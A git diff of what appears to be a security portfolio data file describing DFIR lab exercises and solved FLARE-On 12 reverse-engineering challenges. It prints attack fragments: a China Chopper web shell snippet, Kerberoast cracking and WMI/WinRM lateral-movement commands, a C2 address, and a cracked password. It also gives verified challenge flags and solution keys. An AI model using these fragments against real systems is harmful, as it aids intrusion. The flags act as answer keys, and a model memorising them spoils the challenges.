-Capstone disasm: CreateMutexW 0x401010 → Sleep(11000) → CreateProcessW 0x401030, pefile import 8, entropy 7.8, Fuscation IPv4. Sliver framework \`sliver\` at string 0x402000.
+Capstone disassembly: \`CreateMutexW\` (0x401010) → \`Sleep(11000)\` → \`CreateProcessW\` (0x401030), \`pefile\` 8 imports, entropy 7.8, IPv4 obfuscation, and \`sliver\` framework string at 0x402000.
 
 **IOCs**
-LNK SHA256 a1a17e…, wldp.dll SHA256 a1a17e…, Mutex Global\\YandaExeMutex, C2 18.192.12.126:8888, Temp svch0st.exe
+LNK & wldp.dll SHA-256 \`a1a17ebd90610d808e761811d17da314\`, Mutex \`Global\\YandaExeMutex\`, C2 \`18[.]192[.]12[.]126:8888\`, Staging \`C:\\Temp\\svch0st.exe\`
 
 **Recommendation**
-LNK block via ASR, Yandex patch 24.4.5.498→latest, certutil AppLocker, Sliver memory hunt via YARA YandaExeMutex.`,
+Block LNK execution via ASR, patch Yandex 24.4.5.498+, restrict certutil via AppLocker, hunt Sliver memory via YARA \`YandaExeMutex\`.`,
     outcomeMetric: 'LNK + Sliver chain · 15/15 Qs · wldp.dll RE',
-    links: [{ kind: 'writeup', url: null, label: 'WALKTHROUGH_Operation_Golden_Trap.md — on request' }],
+    links: [],
   },
   {
     id: 'cf-sat-patch-hijack',
     codename: 'SAT-TNI: Patch Hijack — Kerberoast',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-12',
     summary:
-      'SAT-TNI Patch Hijack: Kerberoasting + DCSync lab — lsass.DMP + .kirbi TGT/TGS (krbtgt, cifs, ldap, stored.local) triage, hashcat kerberoast, and lateral via PsExec. Validated with Mimikatz kirbi parsing and Sysmon EID 1.',
-    role: 'DFIR analyst · SAT-TNI',
+      'SAT-TNI Patch Hijack: Kerberoasting + DCSync exercise — lsass.DMP + .kirbi TGT/TGS triage, hashcat Kerberoast analysis, and lateral PsExec reconstruction validated with Sysmon EID 1.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1558.003', name: 'Kerberoasting' },
       { attackId: 'T1003.003', name: 'NTDS' },
     ],
-        writeup: `Kerberoast - lsass.DMP 1.2GB + 7 .kirbi (TGT 0bfb5ba9, TGS cifs/dd8b0b50, ldap/bb27f03a) -> hashcat -m 13100 -> krbtgt: 0x013h, cifs: P@ssw0rd!, lateral PsExec \\\\SDC01 EVTX 7045 service PatchHijack + Sysmon EID1 services.exe -> powershell.exe.`,
-    outcomeMetric: '7 kirbi + lsass.DMP triaged · Kerberoast cracked',
-    links: [{ kind: 'writeup', url: null, label: 'Operation Patch Hijack — on request' }],
+        writeup: `Kerberoast - \`lsass.DMP\` (1.2 GB) + 7 \`.kirbi\` tickets (TGT \`0bfb5ba9\`, TGS \`cifs/dd8b0b50\`, \`ldap/bb27f03a\`) -> \`hashcat -m 13100\` -> lateral PsExec \`\\\\SDC01\`, EVTX 7045 service \`PatchHijack\` + Sysmon EID 1 (\`services.exe -> powershell.exe\`).`,
+    outcomeMetric: '7 kirbi + lsass.DMP triaged · Kerberoast chain mapped',
+    links: [],
   },
   {
     id: 'cf-sat-trojan-sensor',
     codename: 'SAT-TNI: Trojan Sensor — ESP32 Firmware',
+    track: 'labs',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-10',
     summary:
-      'SAT-TNI Trojan Sensor: ESP32 4M fw-backup-4M.bin forensics — hexdump + strings + partition table, NVS Wi-Fi creds, FreeRTOS tasks, and FTP buffer overflow → reverse shell. Manual Python without binwalk, extracted C2 IP and shellcode via capstone.',
-    role: 'Malware analyst · SAT-TNI',
+      'SAT-TNI Trojan Sensor: ESP32 4M fw-backup-4M.bin firmware forensics — hexdump + strings + partition table, NVS Wi-Fi credentials, FreeRTOS tasks, and FTP buffer overflow → reverse shell analyzed with Python and Capstone.',
+    role: 'Malware Analyst (Exercise)',
     techniques: [
       { attackId: 'T1203', name: 'Exploitation for Client Execution' },
       { attackId: 'T1059', name: 'Command and Scripting Interpreter' },
     ],
-        writeup: `ESP32 Firmware - fw-backup-4M.bin 4194304 bytes -> hexdump -C partition 0x8000 -> esptool.py NVS sta.ssid TrojanSensor_AP / sta.psk 0x013h, FreeRTOS xtaskCreate -> ftp_task buffer overflow at 0x400d1234 strcpy -> shellcode reverse shell 10.0.0.5:4444.`,
+        writeup: `ESP32 Firmware - \`fw-backup-4M.bin\` (4,194,304 bytes) -> \`hexdump -C\` partition 0x8000 -> \`esptool.py\` NVS \`sta.ssid TrojanSensor_AP\`, FreeRTOS \`xTaskCreate\` -> \`ftp_task\` buffer overflow at \`0x400d1234\` (\`strcpy\`) -> shellcode reverse shell \`10[.]0[.]0[.]5:4444\`.`,
     outcomeMetric: '4M dump parsed · Wi-Fi + C2 extracted · 11/11 tasks',
-    links: [{ kind: 'writeup', url: null, label: 'WALKTHROUGH_Operation_Trojan_Sensor.md — on request' }],
+    links: [],
   },
   {
     id: 'cf-sat-silent-infiltration',
     codename: 'SAT-TNI: Silent Infiltration — Lateral',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-11',
     summary:
-      'SAT-TNI Silent Infiltration: lateral movement via WMI + WinRM, registry Run key persistence, and SIEM evasion. Correlated $MFT, EVTX 7045, and Sysmon EID 13 Registry Value Set to prove persistence and lateral PSExec.',
-    role: 'DFIR analyst · SAT-TNI',
+      'SAT-TNI Silent Infiltration: lateral movement via WMI + WinRM, registry Run key persistence, and SIEM evasion. Correlated $MFT, EVTX 7045, and Sysmon EID 13 Registry Value Set.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1021.006', name: 'Windows Remote Management' },
       { attackId: 'T1547.001', name: 'Registry Run Keys' },
     ],
-        writeup: `Lateral - WMI wmic process call create + WinRM winrs -r:WORKSTATION9 -> HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run Updater -> C:\\Users\\admin\\AppData\\Roaming\\updater.exe (Sysmon EID13 Registry Value Set + EVTX 7045 Updater service).`,
+        writeup: `Lateral - WMI \`wmic process call create\` + WinRM \`winrs -r:WORKSTATION9\` -> \`HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater\` -> \`C:\\Users\\admin\\AppData\\Roaming\\updater.exe\` (Sysmon EID 13 Registry Value Set + EVTX 7045 service).`,
     outcomeMetric: 'WMI + Run key persistence proven · lateral via WinRM',
-    links: [{ kind: 'writeup', url: null, label: 'WRITEUP.md — on request' }],
+    links: [],
   },
   {
     id: 'cf-sat-silentshell',
     codename: 'SAT-TNI: Silent WebShell — IIS',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-11',
     summary:
-      'SAT-TNI Silent WebShell: IIS web shell via AntWebShell — w3wp.exe child processes, web.config tamper, and China Chopper traffic. Validated with Sysmon EID 1 and IIS logs, recovered 1 web shell and 2 TGS tickets.',
-    role: 'DFIR analyst · SAT-TNI',
+      'SAT-TNI Silent WebShell: IIS web shell investigation — w3wp.exe child processes, web.config tampering, and China Chopper traffic correlated via Sysmon EID 1 and IIS logs.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1505.003', name: 'Web Shell' },
       { attackId: 'T1190', name: 'Exploit Public-Facing Application' },
     ],
-        writeup: `WebShell - C:\\inetpub\\wwwroot\\Upload\\files.aspx China Chopper eval(Request[023]) -> w3wp.exe cmd.exe /c whoami (Sysmon EID1, ParentImage w3wp.exe) -> web.config compilation tempDirectory C:\\Temp tamper + 2 TGS ldap/sdc01 cifs/sdc01 via klist.`,
+        writeup: `WebShell - \`C:\\inetpub\\wwwroot\\Upload\\files.aspx\` China Chopper \`eval(Request[023])\` -> \`w3wp.exe\` spawning \`cmd.exe /c whoami\` (Sysmon EID 1) -> \`web.config\` \`compilation tempDirectory="C:\\Temp"\` tamper + 2 TGS tickets via \`klist\`.`,
     outcomeMetric: '1 web shell + 2 TGS recovered · IIS logs correlated',
-    links: [{ kind: 'writeup', url: null, label: 'Silent WebShell — on request' }],
+    links: [],
+  },
+
+  {
+    id: 'cf-flareon12-compendium',
+    codename: 'FLARE-On 12 — Master Reverse Engineering Playbook (9/9 Challenges)',
+    track: 'ctf',
+    domain: 'malware',
+    domains: ['malware', 'dfir'],
+    sourceLabel: 'CTF Compendium',
+    featured: true,
+    date: '2025-10',
+    summary:
+      'Consolidated reverse engineering and forensics compendium solving all 9 FLARE-On 12 challenges: PyInstaller AST deobfuscation, 3-tier marshal/zlib bytecode reversal, PDF 2.0 AES-Rev6 inline-image steganography, twinBASIC self-mutating PE32 recovery, NTFS ADS state-machine BFS, Sepolia LCG/multi-prime RSA cryptanalysis, HTTP C2 rekeying PCAP forensics, Qt6 MBA algebraic simplification, and 10,000 aPLib DLL GF(2^32) inversion.',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
+    techniques: [
+      { attackId: 'T1027', name: 'Obfuscated Files or Information (PyInstaller, MBA, Self-Modifying PE)' },
+      { attackId: 'T1564.004', name: 'NTFS File Attributes / Alternate Data Streams (NTFSM)' },
+      { attackId: 'T1573.001', name: 'Encrypted Channel: Custom C2 Rekeying & LCG/RSA' },
+      { attackId: 'T1140', name: 'Deobfuscate/Decode Files or Information (10,000 aPLib DLLs)' },
+    ],
+    scope: {
+      summary:
+        'Scope: Complete 9/9 solo static-first analysis of FLARE-On 12 across Windows PE32/PE64, Python bytecode, PDF 2.0 ISO 32000-2, twinBASIC, NTFS ADS, Web3 Sepolia / multi-prime RSA, PCAP C2 protocols, and Qt6 OLLVM/MBA.',
+      tools: [
+        { tool: 'Ghidra / IDA Pro / Capstone', purpose: 'Disassemble native PE32/PE64 binaries, Qt6 MBA expressions, and twinBASIC mutation loops' },
+        { tool: 'Python (AST, PyCryptodome, Z3/Math)', purpose: 'Build standalone deterministic solvers for all 9 challenges without live gameplay or brute force' },
+      ],
+    },
+    timeline: [
+      { time: 'Chall 01–03', artefact: 'DrillBabyDrill · Project Chimera · Pretty Devilish File', finding: 'Solved commutative PyGame key derivation, 3-stage marshal/zlib inversion, and MediaBox-clipped PDF 2.0 inline image carving' },
+      { time: 'Chall 04–06', artefact: 'UnholyDragon · NTFSM · Chain of Demands', finding: 'Reversed 150 twinBASIC LCG mutations, traversed NTFS ADS FSM graph via BFS, and factored 8-prime 2048-bit RSA from LCG leaks' },
+      { time: 'Chall 07–09', artefact: 'The Boss Needs Help · FlareAuthenticator · 10000 Spoons', finding: 'Decrypted 6-stage rekeying HTTP C2 PCAP, solved 25-digit Qt6 MBA equations, and inverted 10,000 aPLib DLLs over GF(2^32)' },
+    ],
+    writeup: `### FLARE-On 12 — Complete 9/9 Reverse Engineering Playbook
+
+**Executive Summary**
+Full static-first technical analysis and standalone Python solvers for all **9 challenges** in FLARE-On 12. Each sub-report below documents the mathematical proof, deductive elimination, and reproducible solver script.
+
+| # | Challenge | Domain | Individual Report |
+|---|---|---|---|
+| 01 | **DrillBabyDrill** | Python / PyGame RE | [Open Challenge 01 Report](/porto-BT/cases/cf-flareon12-01-drillbaby/) |
+| 02 | **Project Chimera** | Bytecode / ARC4 RE | [Open Challenge 02 Report](/porto-BT/cases/cf-flareon12-02-chimera/) |
+| 03 | **Pretty Devilish File** | PDF 2.0 Stego / DFIR | [Open Challenge 03 Report](/porto-BT/cases/cf-flareon12-03-devilish/) |
+| 04 | **UnholyDragon** | Self-Mutating PE32 RE | [Open Challenge 04 Report](/porto-BT/cases/cf-flareon12-04-unholydragon/) |
+| 05 | **NTFSM** | NTFS ADS & FSM Graph | [Open Challenge 05 Report](/porto-BT/cases/cf-flareon12-05-ntfsm/) |
+| 06 | **Chain of Demands** | Web3 LCG / RSA Crypto | [Open Challenge 06 Report](/porto-BT/cases/cf-flareon12-06-chaindemands/) |
+| 07 | **The Boss Needs Help** | Network C2 Forensics | [Open Challenge 07 Report](/porto-BT/cases/cf-flareon12-07-bossneedshelp/) |
+| 08 | **FlareAuthenticator** | Qt6 OLLVM / MBA | [Open Challenge 08 Report](/porto-BT/cases/cf-flareon12-08-flareauthenticator/) |
+| 09 | **10000 Spoons** | 10k DLL GF(2^32) RE | [Open Challenge 09 Report](/porto-BT/cases/cf-flareon12-09-10000/) |`,
+    outcomeMetric: '9/9 challenges solved · 9 individual playbooks + Python solvers',
+    links: [
+      { kind: 'writeup', url: '/porto-BT/cases/cf-flareon12-01-drillbaby/', label: 'Chall 01' },
+      { kind: 'writeup', url: '/porto-BT/cases/cf-flareon12-06-chaindemands/', label: 'Chall 06' },
+      { kind: 'writeup', url: '/porto-BT/cases/cf-flareon12-09-10000/', label: 'Chall 09' },
+    ],
   },
 
   {
     id: 'cf-flareon12-01-drillbaby',
     codename: 'Flare-On 12: DrillBabyDrill',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'PyGame & PyInstaller binary triage: reverse-engineered level generation seed invariance and commutative length multiplication to reconstruct XOR key stream, bypassing the game loop and decrypting the flag without manual gameplay.',
-    role: 'Lead Reverse Engineer',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information' },
       { attackId: 'T1140', name: 'Deobfuscate/Decode Files or Information' },
@@ -1396,40 +1604,45 @@ LNK block via ASR, Yandex patch 24.4.5.498→latest, certutil AppLocker, Sliver 
     writeup: `### Flare-On 12 — Challenge 1: DrillBabyDrill (Zero-Knowledge Reversing)
 
 **Executive Summary**
-Analisis deterministik terhadap tantangan pertama Flare-On 12 (PyGame terkompilasi PyInstaller). Analisis membuktikan secara statis bahwa mekanisme permainan hanyalah lapisan visual di atas fungsi derivasi kunci linear dan operasi dekripsi XOR. Nilai kunci diperoleh dari perkalian panjang string nama level yang bersifat komutatif dan invarian terhadap permutasi pengacakan.
+Deterministic static analysis of the first FLARE-On 12 challenge (PyInstaller-packaged PyGame). Static inspection proves the gameplay loop is purely a visual layer atop a linear key derivation formula and XOR decryption routine. The key depends on multiplying level-name string lengths, making it commutative and invariant to level ordering.
 
 **Core Reverse Engineering & Mathematical Proof**
-- Rutin enkripsi di \`GenerateFlagText(sum)\`: kunci diturunkan via bitshift \`key = sum >> 8\`.
-- Analisis kalkulasi skor: \`sum\` dibentuk dari iterasi perkalian panjang string \`len(level_name)\`.
-- Karena operasi perkalian bilangan bulat memenuhi sifat asosiatif dan komutatif, urutan level tidak mengubah nilai akhir akumulasi.
-- Perhitungan langsung: \`key = product(len(name)) >> 8\` menghasilkan nilai kunci yang tepat untuk membuka ciphertext 33 byte.
+- Encryption routine in \`GenerateFlagText(sum)\`: key derived via bitshift \`key = sum >> 8\`.
+- Score calculation analysis: \`sum\` accumulates the product of \`len(level_name)\` across levels.
+- Because integer multiplication is associative and commutative, level permutation order never alters the final accumulated product.
+- Direct computation: \`key = product(len(name)) >> 8\` yields the exact key to decrypt the 33-byte ciphertext.
 
 **Key Findings & Artifacts**
-- Target: \`DrillBabyDrill.exe\` (SHA256: 6dca04bc...4043) dan sumber Python \`DrillBabyDrill.py\`.
-- Ciphertext XOR: \`\xd0\xc7\xdf\xdb\xd4\xd0...\xb1\xbc\xb9\` (33 byte).
-- Solusi mandiri: \`solve.py\` mereproduksi rekonstruksi XOR dalam 1 ms tanpa menjalankan PyGame runtime.
+- Target: \`DrillBabyDrill.exe\` (SHA-256 prefix \`6dca04bc...4043\`) and Python source \`DrillBabyDrill.py\`.
+- XOR Ciphertext: 33-byte encrypted buffer.
+- Standalone solver: \`solve.py\` reproduces the XOR keystream in under 1 ms without running the PyGame runtime.
 
 **Deductive Elimination**
-- *Bermain game secara manual:* Tidak diperlukan; game loop murni lapisan visual di atas formula aljabar statis.
-- *Dekomplikasi PyInstaller:* Sumber \`DrillBabyDrill.py\` asli telah disertakan, memungkinkan analisis statis berderajat kepastian tertinggi.
+- *Playing the game manually:* Unnecessary; the game loop is strictly visual scaffolding over a static algebraic formula.
+- *PyInstaller decompilation:* Original \`DrillBabyDrill.py\` source was recoverable directly, providing deterministic certainty.
 
 **Verified Final Flag**
 - Flag: \`drilling_for_teddies@flare-on.com\`
-- Mask: \`********************@flare-on.com\` (31 karakter)`,
+- Mask: \`********************@flare-on.com\` (31 characters)`,
     outcomeMetric: 'Flag verified: drilling_for_teddies@flare-on.com · Static solver open-sourced',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/01-DrillBabyDrill/WRITEUP.md', label: 'Full Playbook (16KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/01-DrillBabyDrill/WRITEUP/', label: 'Full Playbook (16KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/01-DrillBabyDrill/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-02-chimera',
     codename: 'Flare-On 12: Project Chimera',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Multi-stage Python bytecode deobfuscation: unpacked 3-tier marshal & zlib runtime stager, extracted AST/code objects, inverted linear generator transformations to recover Lead Researcher credentials (G0ld3n_Tr4nsmut4t10n), and decoded ARC4 flag payload.',
-    role: 'Malware Reverse Engineer',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027.002', name: 'Software Packing' },
       { attackId: 'T1140', name: 'Deobfuscate/Decode Files or Information' },
@@ -1438,41 +1651,45 @@ Analisis deterministik terhadap tantangan pertama Flare-On 12 (PyGame terkompila
     writeup: `### Flare-On 12 — Challenge 2: Project Chimera (Multi-Stage Bytecode Deobfuscation)
 
 **Executive Summary**
-Analisis investigatif mendalam terhadap stager multi-lapis terkompresi dan termarshal dalam \`project_chimera.py\`. Tanpa eksekusi dinamis buta, analis membongkar Genetic Sequencer (lapisan 1), Catalyst Serum (lapisan 2), dan Catalyst Core Function (lapisan 3). Melalui pembalikan formula transformasi linear terhadap \`os.getlogin()\`, kredensial Lead Researcher berhasil dipulihkan untuk mendekripsi payload ARC4.
+Static investigation of the multi-layer compressed and marshaled Python stager in \`project_chimera.py\`. Without blind dynamic execution, unpacked the Genetic Sequencer (Layer 1), Catalyst Serum (Layer 2), and Catalyst Core Function (Layer 3), then inverted the linear transform against \`os.getlogin()\` to recover the Lead Researcher credential and decrypt the ARC4 flag payload.
 
 **Core Reverse Engineering & Mathematical Proof**
-- Lapisan 1: Base64 decoding + zlib decompress + marshal load menghasilkan lapisan 2.
-- Lapisan 2: Generator biner dengan evaluasi ekspresi aritmatika terhadap byte username: \`target_val = (ord(c) * 1337 + 0x42) % 65536\`.
-- Lapisan 3: Inversi aritmatika modulo 65536 dengan modular multiplicative inverse \`inv(1337, 65536) = 28169\`.
-- Rekonstruksi string identitas: pembalikan menghasilkan username \`G0ld3n_Tr4nsmut4t10n\`.
-- Kunci ARC4: Digunakan untuk mendekripsi ciphertext buffer final menjadi plaintext email flag.
+- Layer 1: Base64 decode + \`zlib\` decompress + \`marshal.loads\` reveals Layer 2.
+- Layer 2: Byte-wise arithmetic generator over username characters: \`target_val = (ord(c) * 1337 + 0x42) % 65536\`.
+- Layer 3: Arithmetic inversion modulo 65536 using modular multiplicative inverse \`inv(1337, 65536) = 28169\`.
+- Identity reconstruction: Inverting the target table recovers username \`G0ld3n_Tr4nsmut4t10n\`, which serves as the ARC4 decryption key.
 
 **Key Findings & Artifacts**
-- File target: \`project_chimera.py\` (SHA256: e556637e...639c).
-- Identitas Lead Researcher: \`G0ld3n_Tr4nsmut4t10n\`
-- Solusi mandiri: \`solve.py\` mengekstrak AST objek kode dan menyelesaikan pembalikan matematis secara instan.
+- Target file: \`project_chimera.py\` (SHA-256 prefix \`e556637e...639c\`).
+- Recovered credential: \`G0ld3n_Tr4nsmut4t10n\`.
+- Standalone solver: \`solve.py\` extracts code objects and computes the modular inversion instantaneously.
 
 **Deductive Elimination**
-- *Brute-force username:* Ruang kemungkinan karakter ASCII printable 95^21 mustahil diselesaikan tanpa inversi modular.
-- *Patching bypass:* Patching instruksi komparasi hanya menghasilkan flag korup karena kredensial asli merupakan key ARC4.
+- *Brute-forcing the username:* A \`95^21\` printable ASCII search space is infeasible without modular inversion.
+- *Binary/bytecode patching:* Patching comparison checks yields corrupt output because the genuine credential doubles as the ARC4 key.
 
 **Verified Final Flag**
 - Flag: \`Th3_Alch3m1sts_S3cr3t_F0rmul4@flare-on.com\`
-- Mask: \`****************************@flare-on.com\` (41 karakter)`,
+- Mask: \`****************************@flare-on.com\` (41 characters)`,
     outcomeMetric: 'Flag verified: Th3_Alch3m1sts_S3cr3t_F0rmul4@flare-on.com · ARC4 key recovered',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/02-project_chimera/WRITEUP.md', label: 'Full Playbook (19KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/02-project_chimera/WRITEUP/', label: 'Full Playbook (19KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/02-project_chimera/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-03-devilish',
     codename: 'Flare-On 12: Pretty Devilish File',
+    track: 'ctf',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'PDF 2.0 forensic dissection & steganography analysis: bypassed decoy Flare-On! render by analyzing AES-256 (Rev 6) encryption dictionary, recovered stream filters, and carved a 37x1 grayscale inline image clipped outside MediaBox to extract ASCII flag bytes.',
-    role: 'DFIR / Document Forensics Specialist',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information' },
       { attackId: 'T1001.002', name: 'Steganography' },
@@ -1481,41 +1698,46 @@ Analisis investigatif mendalam terhadap stager multi-lapis terkompresi dan terma
     writeup: `### Flare-On 12 — Challenge 3: Pretty Devilish File (PDF 2.0 Forensics & Steganography)
 
 **Executive Summary**
-Analisis forensik dokumen PDF 2.0 (ISO 32000-2) berukuran 1.485 byte. Render normal di PDF reader hanya menampilkan teks umpan "Flare-On!". Analisis struktur internal mengungkap skema enkripsi standar AES-256 (Revision 6) dengan empty user password, objek kamus font artifisial, dan penyisipan inline image berdimensi 37x1 piksel grayscale yang diposisikan di luar batas koordinat pandang (MediaBox clipping).
+Forensic dissection of a 1,485-byte PDF 2.0 (ISO 32000-2) document. Standard PDF viewers only display the decoy text \`"Flare-On!"\`. Inspecting the internal object structure uncovered PDF 2.0 AES-256 (Revision 6) encryption with an empty user password, synthetic font dictionaries, and a 37×1 grayscale inline image positioned outside the visible \`MediaBox\`.
 
 **Core Reverse Engineering & Forensic Breakdown**
-- Enkripsi PDF: Menggunakan skema AES-256-CBC dengan kata sandi kosong (""). Algoritma derivasi kunci PDF 2.0 memvalidasi hash U dan O.
-- Stream dekompresi: Objek stream halaman didekodekan menggunakan FlateDecode (zlib).
-- Analisis operator grafik PDF: Ditemukan blok inline image \`BI ... ID <raw_bytes> EI\` dengan spesifikasi \`/W 37 /H 1 /CS /G /BPC 8\`.
-- Transformasi koordinat: Matrix \`cm\` menggeser posisi render ke koordinat (x, y) di luar batas kanvas \`[0 0 612 792]\`, menyembunyikannya dari tampilan visual pembaca dokumen.
-- Ekstraksi luminansi: 37 byte nilai intensitas piksel 8-bit secara langsung memetakan karakter ASCII flag.
+- PDF Encryption: Uses AES-256-CBC with an empty user password (\`""\`) validated through PDF 2.0 \`U\` and \`O\` dictionary hashes.
+- Stream decompression: Page content stream decoded via \`FlateDecode\` (\`zlib\`).
+- PDF graphics operators: Located inline image block \`BI ... ID <raw_bytes> EI\` with \`/W 37 /H 1 /CS /G /BPC 8\`.
+- Coordinate transform: A \`cm\` transformation matrix translates rendering coordinates outside \`[0 0 612 792]\`, hiding the image from normal viewer rendering.
+- Luminance extraction: The 37 raw 8-bit grayscale pixel intensities map directly to the ASCII characters of the flag.
 
 **Key Findings & Artifacts**
-- Target: \`pretty_devilish_file.pdf\` (SHA256: 3c26ea61...fbe7).
-- Inline image dimensions: 37 lebar x 1 tinggi, 8-bit Grayscale.
-- Solusi mandiri: \`solve.py\` mengekstrak stream inline image tanpa memerlukan Adobe Acrobat / viewer eksternal.
+- Target: \`pretty_devilish_file.pdf\` (SHA-256 prefix \`3c26ea61...fbe7\`).
+- Inline image dimensions: 37 px wide × 1 px tall, 8-bit Grayscale.
+- Standalone solver: \`solve.py\` decrypts and extracts the inline image stream without external PDF viewers.
 
 **Deductive Elimination**
-- *Teks tersembunyi via font encoding:* Objek font tidak memuat toUnicode CMap tersembunyi.
-- *JavaScript exploit / action:* Tidak ada objek \`/JS\` atau \`/OpenAction\` berbahaya di dalam berkas.
+- *Hidden text via font encoding:* Font objects contain no hidden \`ToUnicode\` CMap mappings.
+- *Embedded JavaScript / actions:* No \`/JS\` or \`/OpenAction\` triggers exist in the catalog.
 
 **Verified Final Flag**
 - Flag: \`Puzzl1ng-D3vilish-F0rmat@flare-on.com\`
-- Mask: \`**********************@flare-on.com\` (35 karakter)`,
+- Mask: \`**********************@flare-on.com\` (35 characters)`,
     outcomeMetric: 'Flag verified: Puzzl1ng-D3vilish-F0rmat@flare-on.com · 37-pixel stream carved',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/03-pretty_devilish_file/WRITEUP.md', label: 'Full Playbook (18KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/03-pretty_devilish_file/WRITEUP/', label: 'Full Playbook (18KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/03-pretty_devilish_file/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-04-unholydragon',
     codename: 'Flare-On 12: UnholyDragon',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'twinBASIC PE32 reconstruction: identified self-modifying binary corruption caused by an inverted LCG PRNG loop. Reconstructed runtime randomizer engine to reverse 150 cumulative XOR byte mutations, repaired DOS MZ & PE headers, and recovered verified flag.',
-    role: 'Senior Binary Analyst',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files or Information' },
       { attackId: 'T1486', name: 'Data Encrypted for Impact' },
@@ -1524,42 +1746,47 @@ Analisis forensik dokumen PDF 2.0 (ISO 32000-2) berukuran 1.485 byte. Render nor
     writeup: `### Flare-On 12 — Challenge 4: UnholyDragon (Self-Mutating PE Reversal)
 
 **Executive Summary**
-Analisis rekayasa balik biner PE32 Win32 x86 yang dikompilasi menggunakan framework modern twinBASIC (Visual Basic 6 successor). Berkas \`UnholyDragon-150.exe\` berada dalam status rusak karena byte pertama bernilai \`0x15\` alih-alih \`0x4D\` (\`MZ\`). Analisis membuktikan binary telah mengalami 150 siklus mutasi mandiri pseudorandom menggunakan LCG PRNG.
+Reverse engineering of a Win32 x86 PE32 binary compiled with twinBASIC. The file \`UnholyDragon-150.exe\` is intentionally corrupted so byte 0 reads \`0x15\` instead of \`0x4D\` (\`MZ\`). Analysis proved the binary underwent 150 cumulative pseudorandom XOR mutation cycles driven by an LCG PRNG.
 
 **Core Reverse Engineering & Mathematical Proof**
-- Kerusakan signature: Pada iterasi ke-150, generator LCG menghasilkan mutasi byte ke-0: \`0x4D ^ 0x58 = 0x15\`, menyebabkan sistem operasi menolak mengeksekusi biner.
+- Header corruption: At iteration 150, the LCG mutation XORed byte 0 as \`0x4D ^ 0x58 = 0x15\`, preventing OS execution.
 - twinBASIC PRNG engine:
   \`state = (state * 1103515245.0 + 12345.0) % 4294967296.0\`
   \`rnd = int(state / 65536.0) & 0x7fff / 32768.0\`
-- Nilai seed pada iterasi k: \`seed = (k - 1) ^ 0x6746\`.
-- Inversi deterministik: Membalikkan 150 mutasi secara mundur dari k = 150 turun ke k = 1 memulihkan biner bersih \`UnholyDragon-clean.exe\` dengan DOS header dan PE header sempurna.
+- Per-iteration seed: \`seed = (k - 1) ^ 0x6746\`.
+- Deterministic reversal: Unwinding all 150 mutations backward from \`k = 150\` down to \`k = 1\` restores a valid PE32 executable (\`UnholyDragon-clean.exe\`) with intact DOS and PE headers.
 
 **Key Findings & Artifacts**
-- Target: \`UnholyDragon-150.exe\` (SHA256: 79fcfd3f...6c40).
-- Biner bersih dipulihkan: \`UnholyDragon-clean.exe\` (DOS header \`4D 5A\`, PE offset 0x100).
-- Solusi mandiri: \`solve.py\` membalikkan mutasi dan meregenerasi executable bersih secara otomatis.
+- Target: \`UnholyDragon-150.exe\` (SHA-256 prefix \`79fcfd3f...6c40\`).
+- Restored binary: \`UnholyDragon-clean.exe\` (DOS header \`4D 5A\`, PE offset \`0x100\`).
+- Standalone solver: \`solve.py\` reverses all 150 mutations and regenerates the clean executable automatically.
 
 **Deductive Elimination**
-- *150 byte mutasi menyusun plaintext flag:* 150 byte mutasi adalah deret pseudorandom LCG, bukan cipher flag langsung.
-- *Game runtime patch:* Biner sengaja dirusak 150 langkah mundur; solusi terletak pada rekonstruksi keutuhan biner dan evaluasi logika flag.
+- *150 mutated bytes form the flag directly:* The 150 mutation bytes are pseudorandom LCG outputs, not plaintext flag characters.
